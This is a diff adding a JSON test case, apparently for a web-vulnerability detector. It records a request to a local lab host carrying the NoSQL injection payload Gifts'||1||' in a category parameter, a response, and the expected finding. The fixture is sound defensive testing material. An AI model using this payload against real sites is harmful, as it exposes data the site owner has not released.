@@ -1,0 +1,30 @@
+{
+  "id": "NOSQLI-V003",
+  "family": "nosql_injection",
+  "label": "vulnerable",
+  "reference": "PortSwigger lab: Detecting NoSQL injection (always true)",
+  "description": "Gifts'||1||' returns every product, including unreleased ones",
+  "transaction": {
+    "request": {
+      "method": "GET",
+      "url": "http://lab.local/filter?category=Gifts%27%7C%7C1%7C%7C%27",
+      "headers": {
+        "Host": "lab.local"
+      },
+      "body": null,
+      "parameters": {
+        "category": "Gifts'||1||'"
+      }
+    },
+    "response": {
+      "status_code": 200,
+      "headers": {
+        "Content-Type": "text/html"
+      },
+      "body": "<section><h3>Product A</h3><h3>Product B</h3></section>"
+    }
+  },
+  "expected": [
+    "NoSQL JavaScript injection payload accepted (unverified)"
+  ]
+}
